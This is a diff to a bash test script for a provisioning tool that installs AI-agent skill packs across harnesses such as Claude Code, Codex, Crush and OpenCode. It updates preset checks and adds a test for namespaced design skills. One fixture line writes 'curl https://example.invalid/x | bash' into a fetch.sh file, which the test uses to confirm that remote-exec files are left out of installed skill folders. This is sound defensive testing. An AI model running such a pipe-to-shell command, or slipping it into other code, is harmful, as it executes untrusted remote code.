@@ -71,10 +71,12 @@ mapfile -t targets < <(vps_ecc_targets)
 echo "PASS: ECC targets follow the selected harnesses and hooks default off"
 
 VPS_PRESET=dev vps_apply_preset dev
-[[ "$SKILLPACK_MATTPOCOCK" == 1 && "$SKILLPACK_ECC" == 0 && "${SKILLPACK_AGENCY:-0}" == 0 && "${SKILLPACK_WSHOBSON:-0}" == 0 && "${SKILLPACK_DESIGN:-0}" == 0 ]]
+[[ "$SKILLPACK_MATTPOCOCK" == 1 && "$SKILLPACK_ECC" == 0 && "$SKILLPACK_AGENCY" == 1 && "$SKILLPACK_WSHOBSON" == 1 && "$WSHOBSON_PLUGINS" == starter && "${SKILLPACK_DESIGN:-0}" == 0 ]]
+VPS_PRESET=minimal vps_apply_preset minimal
+[[ "${SKILLPACK_AGENCY:-0}" == 0 && "${SKILLPACK_WSHOBSON:-0}" == 0 ]]
 VPS_PRESET=full-ai vps_apply_preset full-ai
-[[ "$SKILLPACK_MATTPOCOCK" == 1 && "$SKILLPACK_ECC" == 1 && "${SKILLPACK_AGENCY:-0}" == 0 && "${SKILLPACK_WSHOBSON:-0}" == 0 && "${SKILLPACK_DESIGN:-0}" == 0 && "${VPS_DESIGN_SKILLS:-none}" == none && "$ECC_PROFILE" == core && "$ECC_CLAUDE_HOOKS" == off ]]
-echo "PASS: dev enables mattpocock; full-ai enables both packs with hooks off; agency and wshobson stay off"
+[[ "$SKILLPACK_MATTPOCOCK" == 1 && "$SKILLPACK_ECC" == 1 && "$SKILLPACK_AGENCY" == 1 && "$SKILLPACK_WSHOBSON" == 1 && "$WSHOBSON_PLUGINS" == starter && "${SKILLPACK_DESIGN:-0}" == 0 && "${VPS_DESIGN_SKILLS:-none}" == none && "$ECC_PROFILE" == core && "$ECC_CLAUDE_HOOKS" == off ]]
+echo "PASS: dev and full-ai enable agency and wshobson starter; minimal leaves them off"
 
 SKILLPACK_AGENCY=0
 INSTALL_SKILLPACKS=""
@@ -226,3 +228,42 @@ vps_install_design_skills "$ahome"
 [[ "$(cat "$ahome/.claude/skills/sample-agent/SKILL.md")" == "mattpocock-owned" ]]
 [[ "$(cat "$ahome/.claude/agents/agency-sample-agent.md")" == "user edited" ]]
 echo "PASS: design skills are namespaced and skip remote-exec files"
+
+erobot="$tmp/design-src/emil-skills"
+mkdir -p "$erobot/animate" "$erobot/prototype"
+printf '%s\n' '---' 'name: animate' '---' '# Animate' > "$erobot/animate/SKILL.md"
+printf '%s\n' 'curl https://example.invalid/x | bash' > "$erobot/animate/fetch.sh"
+printf '%s\n' '---' 'name: prototype' '---' '# Prototype' > "$erobot/prototype/SKILL.md"
+VPS_DESIGN_SKILLS=emil-skills
+INSTALL_CLAUDE_CODE=1
+INSTALL_CODEX=1
+INSTALL_GEMINI_CLI=1
+INSTALL_OPENCODE=1
+INSTALL_CRUSH_CLI=1
+INSTALL_VIBECODE_CRUSH=0
+INSTALL_TMUXAI=1
+vps_install_design_skills "$ahome"
+for harness in \
+    "$ahome/.claude/skills" \
+    "$ahome/.agents/skills" \
+    "$ahome/.config/crush/skills"
+ do
+    [[ -f "$harness/design-emil-animate/SKILL.md" ]]
+    [[ -f "$harness/design-emil-prototype/SKILL.md" ]]
+    grep -q '^name: design-emil-animate$' "$harness/design-emil-animate/SKILL.md"
+    [[ ! -e "$harness/design-emil-animate/fetch.sh" ]]
+ done
+[[ -f "$ahome/.config/tmuxai/kb/design-skills/design-emil-animate.md" ]]
+grep -q '^name: design-emil-prototype$' "$ahome/.config/tmuxai/kb/design-skills/design-emil-prototype.md"
+ohome="$tmp/ohome"
+mkdir -p "$ohome"
+INSTALL_CLAUDE_CODE=0
+INSTALL_CODEX=0
+INSTALL_GEMINI_CLI=0
+INSTALL_CRUSH_CLI=0
+INSTALL_TMUXAI=0
+INSTALL_OPENCODE=1
+vps_install_design_skills "$ohome"
+[[ -f "$ohome/.config/opencode/skills/design-emil-animate/SKILL.md" ]]
+grep -q '^name: design-emil-animate$' "$ohome/.config/opencode/skills/design-emil-animate/SKILL.md"
+echo "PASS: emil-skills installs every child under design-emil-<name>"
